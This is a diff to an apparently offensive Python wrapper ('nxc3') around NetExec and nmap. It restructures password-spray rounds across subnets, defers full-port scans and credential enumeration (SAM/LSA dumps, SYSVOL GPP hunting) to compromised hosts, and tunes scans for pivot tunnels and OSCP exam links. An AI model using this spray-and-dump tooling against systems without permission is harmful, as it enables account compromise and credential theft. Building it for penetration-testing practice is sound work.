-        if nmap_future is not None:
+        # collect the background nmap service scan (unless the caller will do it
+        # later — spray defers this so a slow full-port scan doesn't stall rounds)
+        if nmap_future is not None and await_nmap:
             if show_progress: self._spin_nmap(nmap_future, target)
             try:
                 result.nmap_ports = nmap_future.result()
@@ -2044,7 +2548,8 @@ class NxcPlus:
         # Union in ports the TCP probe proved open but nmap's -sV dropped under
         # tunnel packet loss. A port we authenticated against IS open, full
         # stop - so PORTS never hides e.g. LDAP 389 on a DC after a valid login.
-        if self.nmap:
+        # Deferred-nmap callers augment once they've collected the scan.
+        if self.nmap and await_nmap:
             self._augment_ports(result)
 
         result.elapsed = time.time() - start
@@ -2109,34 +2614,47 @@ class NxcPlus:
             ex.pivot_subnets = sorted(set(ex.pivot_subnets) | set(r.pivot_subnets))
 
     # ── spray mode ─────────────────────────────────────────────────────
+    def _apply_spray_nmap_default(self) -> None:
+        """Spray default: a fast top-N sweep on every host, upgrading only the
+        boxes we get into to the full all-ports scan — a subnet spray doesn't
+        need a deep scan of every box it never logged into. --deep (or an
+        explicit --quick/--nmap-top/--ports) opts out of this split."""
+        if self.nmap and not self.deep and not self._nmap_depth_explicit:
+            self.nmap_full = False
+            self.nmap_top  = NMAP_SPRAY_QUICK_TOP
+            self._spray_full_on_hit = True
+            if not self.quiet:
+                print_info("[*]", f"nmap: top {NMAP_SPRAY_QUICK_TOP} on all, full "
+                                  f"65535 only on hosts with a hit  (--deep for all)")
+
     def _run_spray(self) -> int:
         """Creds-first loop: one credential per round across all targets.
         Safe against lockout — max 1 attempt per account per observation window."""
 
-        # Pre-probe all targets
-        print_info("[*]", f"pre-probing {len(self.targets)} targets...")
-        alive: list[tuple[str,list[str]]] = []
-        if self.no_port_probe:
-            alive = [(t, list(self.protocols)) for t in self.targets]
-        else:
-            with ThreadPoolExecutor(max_workers=self.workers) as pool:
-                futs = {pool.submit(probe_protocols, t, self.protocols): t
-                        for t in self.targets}
-                for f in as_completed(futs):
-                    t = futs[f]
-                    try:
-                        protos = f.result()
-                        if protos: alive.append((t, protos))
-                    except Exception: pass
-        print_info("[*]", f"alive: {len(alive)}/{len(self.targets)} targets")
+        # Reuse the one shared discovery pass (also used by calibration + the
+        # lockout pre-flight) so they never disagree about which hosts are up.
+        alive = list(self._live_hosts().items())
         if not alive:
-            print_info("[!]", "no reachable targets"); return 0
+            print_info("[!]", self._unreachable_msg()); return 0
+
+        self._apply_spray_nmap_default()
 
         print()
 
         orig_creds  = self.creds
         results_map: dict[str, TargetResult] = {}
 
+        # Spray's two bars mean different things from a normal scan: the overall
+        # bar counts credential ROUNDS (users×passwords/hashes), the inner bar
+        # counts IPs tried this round. Relabel them, and seed the totals before
+        # the heartbeat starts so it never flashes the stale host count.
+        with self._progress_lock:
+            self._overall_noun = "rounds"
+            self._current_noun = "ips"
+            self._scan_done = 0
+            self._scan_total = len(orig_creds)
+            self._done = 0
+            self._total = len(alive)
         self._start_heartbeat()
         for round_idx, cred in enumerate(orig_creds):
             if self._stop.is_set(): break
@@ -2144,7 +2662,7 @@ class NxcPlus:
             # Delay between rounds
             if round_idx > 0 and self.spray_delay > 0:
                 preview = (cred.secret[:2] + "***") if cred.secret else "(kerberos)"
-                self._hb_pause = True            # let the countdown own the line
+                self._hb_pause.set()             # let the countdown own the line
                 for remaining in range(self.spray_delay, 0, -1):
                     if self._stop.is_set(): break
                     sys.stderr.write(
@@ -2153,23 +2671,31 @@ class NxcPlus:
                     sys.stderr.flush()
                     time.sleep(1)
                 sys.stderr.write("\r\033[K"); sys.stderr.flush()
-                self._hb_pause = False
+                self._hb_pause.clear()
 
+            # No per-round scroll line — the single bar carries it: the rounds
+            # counter ticks up and fills, and the current cred shows as the phase.
             preview = (cred.secret[:2] + "***") if cred.secret else "(kerberos)"
-            print_info("[*]", f"round {round_idx+1}/{len(orig_creds)}  —  "
-                              f"{cred.user}:{preview}  against {len(alive)} targets")
-
             self.creds = [cred]
             with self._progress_lock:
                 self._scan_done = round_idx
                 self._scan_total = len(orig_creds)
                 self._done  = 0
                 self._total = len(alive)
+                self._phase = f"{cred.user}:{preview}"
                 self._redraw()
 
             for target, open_protos in alive:
                 if self._stop.is_set(): break
-                r = self._scan_target(target, preprobed_protos=open_protos)
+                # show_progress=False: the round bar + heartbeat own the status
+                # line (a per-protocol bar here would clobber the round counts).
+                # await_nmap=False: don't block the round on the full nmap — it
+                # runs in the background and is collected after the last round.
+                # do_enum=False: the credentialed enum is slow over a tunnel, so
+                # defer it to the end instead of stalling the round (and the
+                # policy re-check that sits behind it).
+                r = self._scan_target(target, preprobed_protos=open_protos,
+                                      show_progress=False, await_nmap=False, do_enum=False)
                 if target not in results_map:
                     results_map[target] = r
                 else:
@@ -2177,13 +2703,89 @@ class NxcPlus:
                 with self._progress_lock:
                     self._done += 1; self._redraw()
 
+                # Pre-flight couldn't read the policy? Re-read it with a hit that
+                # actually CAN — a domain user (any can read the domain policy) or
+                # a local admin (needed for the local SAM policy). A plain local
+                # user can't, so skip those rather than waste a read and give up.
+                if (not self._policy_known and self._policy_attempts < 8
+                        and not self._stop.is_set()):
+                    cap = [x for x in r.successes
+                           if x.protocol == "smb" and not x.is_guest and x.secret
+                           and (not x.local_auth or x.is_admin)]
+                    s = next((x for x in cap if x.is_admin), None) or (cap[0] if cap else None)
+                    if s:
+                        self._recheck_policy_with_cred(
+                            s, r.real_ip or target, len(orig_creds) - round_idx)
+
             self._clear_progress()
 
-        self._stop_heartbeat()
         self.creds = orig_creds
+        results = list(results_map.values())
+
+        # nmap is the slow part, so run it as its own clearly-labelled phase
+        # AFTER the fast cred spray — not blocking every round on it (which left
+        # the bar sitting at 0 while host 1's full-port scan ground away). The
+        # scans were submitted in the background during the rounds; collect them.
+        if self.nmap and not self._stop.is_set():
+            base_scope = (f"port {self.nmap_portlist}" if self.nmap_portlist
+                          else "all 65535 ports" if self.nmap_full
+                          else f"top {self.nmap_top} ports")
+            with self._progress_lock:
+                self._overall_noun = "ips"
+                self._scan_done = 0
+                self._scan_total = len(results)
+                self._done = self._total = 0
+                self._phase = f"nmap service scan · {base_scope} · this is the slow part"
+                self._redraw()
+            for i, r in enumerate(results, 1):
+                if self._stop.is_set(): break
+                hit = bool(r.successes or r.guests or r.anon_smb)
+                upgrade = self._spray_full_on_hit and hit
+                scope = "all 65535 ports (hit host)" if upgrade else base_scope
+                with self._progress_lock:
+                    self._phase = f"nmap {r.real_ip or r.target} · {scope} · this is the slow part"
+                    self._redraw()
+                if upgrade:
+                    # we got into this box — scan every port, not just the top-N
+                    try: r.nmap_ports = self._nmap_scan(r.real_ip or r.target, full=True)
+                    except Exception: pass
+                else:
+                    fut = self._nmap_futures.get(r.target)
+                    if fut is not None:
+                        try: r.nmap_ports = fut.result()
+                        except Exception: pass
+                self._augment_ports(r)
+                with self._progress_lock:
+                    self._scan_done = i
+                    self._redraw()
+            self._clear_progress()
+
+        # Credentialed enum, deferred from the rounds, now runs once per host
+        # that got a hit — shares, logged-on users, SAM/LSA on an admin, GPP on
+        # a DC. Slow over a tunnel, hence its own labelled phase at the end.
+        if self.auto_enum and not self._stop.is_set():
+            enrich = [r for r in results if r.successes or r.guests or r.anon_smb]
+            if enrich:
+                with self._progress_lock:
+                    self._overall_noun = "ips"
+                    self._scan_done = 0
+                    self._scan_total = len(enrich)
+                    self._done = self._total = 0
+                    self._redraw()
+                for i, r in enumerate(enrich, 1):
+                    if self._stop.is_set(): break
+                    with self._progress_lock:
+                        self._phase = f"enum {r.real_ip or r.target} · shares / loot"
+                        self._redraw()
+                    self._enrich(r)
+                    with self._progress_lock:
+                        self._scan_done = i
+                        self._redraw()
+                self._clear_progress()
+
+        self._stop_heartbeat()
 
         # Print results
-        results = list(results_map.values())
         for r in results:
             print_target_block(r, self.extra_hash, self.verbose)
             sys.stdout.flush()
@@ -2211,8 +2813,10 @@ class NxcPlus:
                           f"for live hosts ...")
         alive: dict[str, list[str]] = {}
         conc = min(len(targets), max(self.workers, 40))
+        _pk = self._probe_kw()
+        _to, _rt = _pk.get("timeout", PORT_PROBE_TIMEOUT), _pk.get("retries", 1)
         with ThreadPoolExecutor(max_workers=conc) as pool:
-            futs = {pool.submit(probe_protocols, t, self.protocols): t
+            futs = {pool.submit(probe_protocols, t, self.protocols, _to, _rt): t
                     for t in targets}
             done = 0
             for f in as_completed(futs):
@@ -2239,11 +2843,41 @@ class NxcPlus:
 
     # ── normal mode ────────────────────────────────────────────────────
     def run(self) -> int:
-        if self.spray:
-            if not self.quiet: self._print_banner()
-            return self._run_spray()
+        # Guarantee the background nmap pool is torn down on every exit path
+        # (normal, spray, exception, Ctrl-C) instead of relying on the
+        # interpreter's atexit join. cancel_futures drops any queued-but-unstarted
+        # scans; cancel() has already terminated the in-flight nmap procs.
+        try:
+            return self._run()
+        finally:
+            self._nmap_pool.shutdown(wait=False, cancel_futures=True)
 
+    def _run(self) -> int:
         if not self.quiet: self._print_banner()
+
+        # Fast dead-pivot check: if the route to the targets runs through an
+        # interface that's DOWN, nothing is reachable — say exactly that and stop,
+        # before wasting time probing (the usual cause is a dropped ligolo tunnel).
+        if self.targets and not self.no_port_probe:
+            dev, _ = _route_to(self.targets[0])
+            if dev and _iface_down(dev):
+                print_info("[!]", self._unreachable_msg())
+                return 0
+
+        # OSCP links (exam VPN tun0, or a ligolo pivot) have no lockout — run a
+        # fast, link-calibrated spray there instead of the lockout-safe dance.
+        self._tune_for_oscp_link()
+
+        # Auto-tune concurrency to the link before anything fans out: over a
+        # pivot tunnel, measure it and size workers (the lossy link / big scans).
+        self._calibrate_link()
+
+        # Decide fast-vs-safe from the real lockout policy before any auth test.
+        # May flip self.spray / self.spray_delay, so it runs before the dispatch.
+        self._lockout_preflight()
+
+        if self.spray:
+            return self._run_spray()
 
         # For a large target set (e.g. a CIDR), sweep for live hosts first and
         # deep-scan only those — the nmap+enum pipeline should run on real hosts,
@@ -2253,7 +2887,7 @@ class NxcPlus:
                 and len(self.targets) > max(self.target_workers, 8)):
             preprobed = self._discover_live(self.targets)
             if not preprobed:
-                print_info("[!]", "no reachable targets"); return 0
+                print_info("[!]", self._unreachable_msg()); return 0
             self.targets = [t for t in self.targets if t in preprobed]
             print()
 
@@ -2383,8 +3017,6 @@ class NxcPlus:
 
     # ── banner ─────────────────────────────────────────────────────────
     def _print_banner(self) -> None:
-        pl = ("all" if len(self.protocols) == len(ALL_PROTOCOLS)
-              else ",".join(self.protocols))
         cl = f"{len(self.passwords)}p / {len(self.hashes)}h"
         print()
         print_info("[*]", f"{CYAN}{BOLD}nxc3{RESET}  |  "
@@ -2392,18 +3024,9 @@ class NxcPlus:
                           f"{len(self.users)} users  {cl}  {self.workers} workers")
         if not self.spray:
             print_info("[*]", f"target workers: {self.target_workers}")
-        print_info("[*]", f"protocols: {pl}  timeout: {NETEXEC_TIMEOUT}s/attempt")
         if self.spray:
             delay_str = f"{self.spray_delay}s delay" if self.spray_delay else "no delay"
             print_info("[*]", f"mode: SPRAY  ({delay_str} between rounds)")
-        if self.auto_enum:
-            print_info("[*]", "auto-enum: ON — valid logins pull shares + "
-                              "logged-on users; admin hits dump SAM/LSA; "
-                              "DCs hunt SYSVOL GPP creds  (--no-enum to skip)")
-        if self.timeout_skip:
-            print_info("[*]", "timeout-skip: enabled — dead hosts skipped quickly")
-        if self.notify:
-            print_info("[*]", "desktop alerts: ON — popup on every hit  (--no-notify to silence)")
         # nxc creates --log with open(path, "x") behind an exists-check. With
         # fifteen nxc starting together, two can pass the check and the second
         # dies with FileExistsError. Create the file first; they all append.
@@ -3007,6 +3630,10 @@ def parse_args() -> argparse.Namespace:
         metavar="SECONDS",
         help=f"Seconds to wait between spray rounds. Default: {DEFAULT_SPRAY_DELAY}. "
              "Set 0 for no delay (only safe on non-AD or permissive policy).")
+    spray.add_argument("--no-ad", action="store_true",
+        help="No lockout risk (standalone / local-auth boxes): skip the lockout "
+             "pre-flight and run full-speed parallel. Default reads the domain "
+             "password policy first and only sprays if a lockout is in force.")
 
     out = p.add_argument_group("OUTPUT")
     out.add_argument("-o", "--output",
@@ -3043,15 +3670,29 @@ def parse_args() -> argparse.Namespace:
         help="Service-scan only these ports: 80,21  or  80 21  or  4505-4506. "
              "(-p is the password, so ports use --ports.)")
     recon.add_argument("--quick", action="store_true",
-        help="Scan only nmap's top ports (see --nmap-top) instead of all 65535. "
-             "Faster, and it misses things: the default is the full two-stage scan.")
-    recon.add_argument("--full", action="store_true", help=argparse.SUPPRESS)   # now the default
+        help="Scan only nmap's top ports (see --nmap-top) instead of all 65535, "
+             "everywhere. Faster, and it misses things.")
+    recon.add_argument("--deep", action="store_true",
+        help=f"Full all-65535-port nmap on every host from the start. Spray "
+             f"otherwise sweeps top {NMAP_SPRAY_QUICK_TOP} on all hosts and only "
+             f"goes full on hosts where a credential landed.")
+    recon.add_argument("--full", action="store_true", help=argparse.SUPPRESS)   # alias for --deep
     recon.add_argument("--nmap-top", type=int, default=None, metavar="N",
         help="Scan only the top-N TCP ports (implies --quick). Default off: full scan.")
     recon.add_argument("--nmap-rate", type=int, default=5000, metavar="N",
         help="nmap --min-rate. Default: 5000.")
     recon.add_argument("--nmap-timeout", type=int, default=300, metavar="SEC",
         help="Max seconds per nmap stage. Default: 300.")
+    recon.add_argument("--tunnel", action="store_true",
+        help="Force pivot-tunnel mode for every target: gentler nmap timing + "
+             "retries, and calibrate concurrency to the link (below). "
+             "Auto-detected per-target otherwise; use this for a double-pivot "
+             "the route table can't see as lossy.")
+    recon.add_argument("--no-calibrate", action="store_true",
+        help="Skip the automatic link-speed calibration that runs over a tunnel "
+             f"(measures RTT + loss under load and sizes workers to it); fall "
+             f"back to the fixed {TUNNEL_TARGET_CAP}-target/{TUNNEL_WORKERS_CAP}-"
+             "worker cap instead.")
     misc.add_argument("-w", "--workers", type=int, default=DEFAULT_WORKERS,
         metavar="N",
         help=f"Parallel workers per target. Default: {DEFAULT_WORKERS}.")
@@ -3173,6 +3814,12 @@ def main() -> int:
             auto_enum=not args.no_enum, timeout_skip=args.timeout_skip,
             deleg=not args.no_deleg, domain=args.domain,
             notify=not args.no_notify,
+            force_tunnel=args.tunnel, no_ad=args.no_ad,
+            no_calibrate=args.no_calibrate,
+            deep=args.deep or args.full,
+            # user chose a specific nmap depth -> spray won't apply its top-N
+            # default or the full-on-hit upgrade.
+            nmap_depth_explicit=bool(args.quick or args.nmap_top is not None or args.ports),
             # --nmap-top N implies top-N scan (don't require --quick as well).
             # --quick alone keeps its default top-1000.
             nmap=not args.no_nmap,
